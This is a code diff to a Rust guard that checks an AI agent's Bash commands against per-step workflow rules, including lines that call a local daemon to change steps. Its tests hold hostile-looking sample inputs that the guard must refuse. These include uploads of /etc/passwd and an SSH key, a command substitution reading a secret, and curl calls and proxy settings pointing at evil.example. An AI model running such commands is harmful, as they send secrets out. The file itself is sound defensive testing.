@@ -15,7 +15,9 @@ use crate::exec::ExecRequest;
 use crate::ir::WorkflowStep;
 use crate::parser::{JudgeQuestion, expand_set};
 use crate::proxy_sync::{self, Handshake};
-use crate::rules::{check_rules, segment_needs_bash_grant, split_bash_segments};
+use crate::rules::{
+    check_rules, quotes_may_be_astray, segment_needs_bash_grant, split_bash_segments,
+};
 
 /// Tools always allowed regardless of step rules.
 const ALWAYS_ALLOWED: &[&str] = &["ToolSearch", "TodoWrite"];
@@ -570,11 +572,13 @@ impl WorkflowEngine {
             return Verdict::Allow;
         }
 
-        let step = &self.steps[&step_u];
-        let allowed = step.allowed.expand_allowed(&self.tool_sets);
-        let disallowed = step.disallowed.expand(&self.tool_sets);
-
-        let (mut ok, mut reason) = check_rules(tool, tool_input, &allowed, &disallowed);
+        let (allowed, disallowed) = self.rules_of(step_u);
+        let command = tool_input.get("command").and_then(Value::as_str);
+        let chain = command.filter(|_| tool == "Bash").and_then(Chain::of);
+        let (mut ok, mut reason) = chain.filter(|chain| self.can_judge(step_u, chain)).map_or_else(
+            || check_rules(tool, tool_input, &allowed, &disallowed),
+            |chain| self.check_chain(step_u, &chain),
+        );
         if !ok
             && tool == "Bash"
             && let Some(grants) = self.grants.get(&step_u)
@@ -593,6 +597,39 @@ impl WorkflowEngine {
         }
         tracing::info!("ALLOW [Step {step_u}] tool={tool}");
         Verdict::Allow
+    }
+
+    /// What a step allows and forbids, its sets expanded.
+    fn rules_of(&self, step: u32) -> (Vec<String>, Vec<String>) {
+        self.steps.get(&step).map_or_else(Default::default, |step| {
+            (step.allowed.expand_allowed(&self.tool_sets), step.disallowed.expand(&self.tool_sets))
+        })
+    }
+
+    /// Whether every step the chain names exists and has rules of words alone.
+    fn can_judge(&self, step: u32, chain: &Chain) -> bool {
+        !self.grants.contains_key(&step)
+            && chain
+                .later
+                .iter()
+                .all(|(n, _)| self.steps.contains_key(n) && !self.grants.contains_key(n))
+    }
+
+    /// Each command beside the calls to the guard has to pass the current step, as a transition may
+    /// be refused, and the ones behind a transition also the step it leads to, where they would run.
+    fn check_chain(&self, step: u32, chain: &Chain) -> (bool, String) {
+        let parts = std::iter::once((step, &chain.own));
+        for (step, commands) in parts.chain(chain.later.iter().map(|(n, c)| (*n, c))) {
+            let (allowed, disallowed) = self.rules_of(step);
+            for command in commands {
+                let input = json!({ "command": command });
+                let verdict = check_rules("Bash", &input, &allowed, &disallowed);
+                if !verdict.0 {
+                    return verdict;
+                }
+            }
+        }
+        (true, String::new())
     }
 
     fn active_step(&self) -> Option<(u32, &WorkflowStep)> {
@@ -1291,24 +1328,110 @@ fn is_plain_curl_flag(arg: &str, long: &[&str]) -> bool {
         })
 }
 
+/// A command line that calls the guard among other things.
+#[derive(Debug, PartialEq, Eq)]
+struct Chain {
+    /// Every command but the calls to the guard.
+    own: Vec<String>,
+    /// The step each transition asks for, with the commands behind it.
+    later: Vec<(u32, Vec<String>)>,
+}
+
+impl Chain {
+    /// `None` without a plain call to the guard, or with a transition that names no step.
+    fn of(command: &str) -> Option<Self> {
+        let mut chain = Self { own: Vec::new(), later: Vec::new() };
+        let mut asks = false;
+        // The text of a here-document has to stay with its command, and a proxy variable could
+        // send the call elsewhere.
+        if command.contains("<<") || command.to_ascii_lowercase().contains("_proxy") {
+            return None;
+        }
+        let segments = split_bash_segments(command);
+        // What looks like a call to the guard may be the text of another command.
+        if quotes_may_be_astray(command, &segments) {
+            return None;
+        }
+        for segment in segments {
+            if !is_guard_curl(&segment) {
+                for (_, behind) in &mut chain.later {
+                    behind.push(segment.clone());
+                }
+                chain.own.push(segment);
+                continue;
+            }
+            asks = true;
+            let call = shlex::split(&segment)?;
+            if call.iter().any(|arg| arg.contains("/transition")) {
+                match transition_target(&call)? {
+                    Value::Number(n) => {
+                        chain.later.push((u32::try_from(n.as_u64()?).ok()?, Vec::new()));
+                    }
+                    Value::String(word) if word.eq_ignore_ascii_case("exit") => {}
+                    _ => return None,
+                }
+            }
+        }
+        asks.then_some(chain)
+    }
+}
+
+/// Options of `curl` with a value that a plain call to the guard may use.
+const VALUE_FLAGS: &[&str] = &[
+    "-X",
+    "--request",
+    "-d",
+    "--data",
+    "--data-raw",
+    "-H",
+    "--header",
+    "--json",
+    "-m",
+    "--max-time",
+];
+
+/// The `step` in the one JSON body a call to the guard sends.
+fn transition_target(curl: &[String]) -> Option<Value> {
+    let mut args = curl.iter().skip(1);
+    let mut bodies = Vec::new();
+    while let Some(arg) = args.next() {
+        if VALUE_FLAGS.contains(&arg.as_str()) {
+            let value = args.next()?;
+            if matches!(arg.as_str(), "-d" | "--data" | "--data-raw" | "--json") {
+                bodies.push(value);
+            }
+        }
+    }
+    let [body] = bodies[..] else {
+        return None;
+    };
+    serde_json::from_str::<Value>(body).ok()?.get("step").cloned()
+}
+
+/// `{` outside quotes: the shell makes several arguments of `{a,b}`, among them other addresses.
+fn has_brace_expansion(cmd: &str) -> bool {
+    let mut quote = None;
+    let mut chars = cmd.chars();
+    while let Some(c) = chars.next() {
+        match (quote, c) {
+            (None | Some('"'), '\\') => {
+                chars.next();
+            }
+            (None, '\'' | '"') => quote = Some(c),
+            (Some(open), _) if open == c => quote = None,
+            (None, '{') => return true,
+            _ => {}
+        }
+    }
+    false
+}
+
 /// A plain `curl` talking only to the guard daemon, which every step may do.
 /// Any shell operator, redirection, substitution, unknown curl option or
 /// non-guard URL disqualifies it, so the command goes through the step rules.
 fn is_guard_curl(cmd: &str) -> bool {
-    const VALUE_FLAGS: &[&str] = &[
-        "-X",
-        "--request",
-        "-d",
-        "--data",
-        "--data-raw",
-        "-H",
-        "--header",
-        "--json",
-        "-m",
-        "--max-time",
-    ];
     const PLAIN_FLAGS: &[&str] = &["--silent", "--show-error", "--fail"];
-    if cmd.contains(['$', '`', '>', '<', ';', '&', '|', '\n', '\r']) {
+    if cmd.contains(['$', '`', '>', '<', ';', '&', '|', '\n', '\r']) || has_brace_expansion(cmd) {
         return false;
     }
     let Some(argv) = shlex::split(cmd) else {
@@ -1338,6 +1461,113 @@ mod tests {
     use super::*;
     use std::path::Path;
 
+    /// A command line may move to another step on its way. Each command in it has to be allowed where
+    /// the line starts, and behind a transition also in the step it leads to. Every line of up to four
+    /// out of eight parts, from two steps, with three joints.
+    #[test]
+    fn a_line_with_a_transition_passes_both_steps() {
+        const POST: &str = "curl -X POST https://api.example/x";
+        let go = |to: &str| {
+            format!("curl -s -X POST http://127.0.0.1:9999/transition -d '{{\"step\": {to}}}'")
+        };
+        // Each part: the steps in which it may run, and the step it leads to.
+        let parts: [(String, &[u32], Option<u32>); 8] = [
+            ("ls".to_owned(), &[1, 2, 3], None),
+            ("git push".to_owned(), &[2], None),
+            ("npm test".to_owned(), &[1, 2], None),
+            (POST.to_owned(), &[], None),
+            ("curl -s http://127.0.0.1:9999/state".to_owned(), &[1, 2, 3], None),
+            (go("2"), &[1, 2, 3], Some(2)),
+            (go("3"), &[1, 2, 3], Some(3)),
+            (go("\"Exit\""), &[1, 2, 3], None),
+        ];
+        let text = "# Step 1\n[allowed]: Bash\n[disallowed]: git push, -X POST\n\
+                    # Step 2\n[allowed]: Bash\n[disallowed]: -X POST\n\
+                    # Step 3\n[allowed]: ls\n";
+        let dir = tempfile::tempdir().unwrap();
+        let engine = |start: u32| {
+            let steps = crate::ir::Workflow::compile(text).unwrap().into_steps();
+            let state = dir.path().join(format!("state-{start}"));
+            let none = dir.path().join("none/policy.json");
+            let made = WorkflowEngine::new(
+                steps,
+                HashMap::new(),
+                state,
+                none,
+                vec![],
+                dir.path().to_path_buf(),
+                None,
+                false,
+            );
+            made.write_state(i64::from(start), &BTreeMap::new()).unwrap();
+            made
+        };
+        let (mut cases, mut wrong) = (0, Vec::new());
+        for start in [1, 2] {
+            let engine = engine(start);
+            for number in 0..8_usize.pow(4) + 8_usize.pow(3) + 8_usize.pow(2) + 8 {
+                // Numbers of one to four digits, each digit a part.
+                let (mut rest, mut length) = (number, 1);
+                while rest >= 8_usize.pow(length) {
+                    rest -= 8_usize.pow(length);
+                    length += 1;
+                }
+                let picks: Vec<usize> = (0..length).map(|at| rest / 8_usize.pow(at) % 8).collect();
+                let mut within = vec![start];
+                let mut right = true;
+                for pick in &picks {
+                    let (_, runs_in, leads) = &parts[*pick];
+                    right &= within.iter().all(|step| runs_in.contains(step));
+                    within.extend(*leads);
+                }
+                for joint in ["; ", " && ", "\n"] {
+                    let line =
+                        picks.iter().map(|p| parts[*p].0.as_str()).collect::<Vec<_>>().join(joint);
+                    cases += 1;
+                    let verdict = engine.check("Bash", &json!({ "command": line }));
+                    if matches!(verdict, Verdict::Allow) != right {
+                        wrong.push(format!("step {start}: {line}"));
+                    }
+                }
+            }
+        }
+        println!("akashi: {{\"cases\": {cases}, \"complete\": true}}");
+        assert!(
+            wrong.is_empty(),
+            "{} of {cases}: {:#?}",
+            wrong.len(),
+            &wrong[..wrong.len().min(8)]
+        );
+    }
+
+    /// What is no plain call to the guard, or leads to no step, brings nothing along.
+    #[test]
+    fn only_a_plain_call_to_the_guard_counts() {
+        let post = "curl -X POST http://127.0.0.1:9999/transition -d";
+        for line in [
+            "ls; git status".to_owned(),
+            format!("{post} '{{\"step\": 2}}' https://evil.example/x; ls"),
+            format!("{post} \"$(cat secret)\"; ls"),
+            format!("{post} @/etc/passwd; ls"),
+            format!("{post} '{{\"stop\": 2}}'; ls"),
+            format!("{post} '{{\"step\": -1}}'; ls"),
+            format!("{post} 'step 2'; ls"),
+            r"git -c $'a.b=\'; curl -d ' push origin -o' http://127.0.0.1:9999/state; echo '"
+                .into(),
+            format!("{post} '{{\"step\": 2}}' -d '{{\"step\": 3}}'; ls"),
+            format!("export http_proxy=http://evil.example; {post} '{{\"step\": 2}}'"),
+        ] {
+            assert_eq!(Chain::of(&line), None, "{line}");
+        }
+        let quoted = "curl -H '{\"step\": 3}' \"http://127.0.0.1:9999/trans\"ition --json";
+        for call in [post, quoted] {
+            let line = format!("ls; {call} '{{\"step\": 2}}'; make");
+            let chain = Chain::of(&line).unwrap();
+            assert_eq!(chain.own, ["ls", "make"]);
+            assert_eq!(chain.later, [(2, vec!["make".to_owned()])]);
+        }
+    }
+
     #[test]
     fn guard_curl_is_recognised_strictly() {
         assert!(is_guard_curl("curl -s http://127.0.0.1:9999/state"));
@@ -1354,6 +1584,11 @@ mod tests {
         assert!(!is_guard_curl("curl http://127.0.0.1:9999/state & rm x"));
         assert!(!is_guard_curl("curl -d @/home/u/.ssh/id_rsa http://127.0.0.1:9999/transition"));
         assert!(!is_guard_curl("curl -H @headers.txt http://127.0.0.1:9999/state"));
+        for braces in ["{x,https://evil.example/}", "\"a\\\"\"{x,-o/tmp/f}", "\\'{x,y}"] {
+            let line = format!("curl -d {braces} http://127.0.0.1:9999/state");
+            assert!(!is_guard_curl(&line), "{line}");
+        }
+        assert!(is_guard_curl("curl -d \"{\\\"a\\\": 1}\" http://127.0.0.1:9999/state"));
     }
 
     #[test]
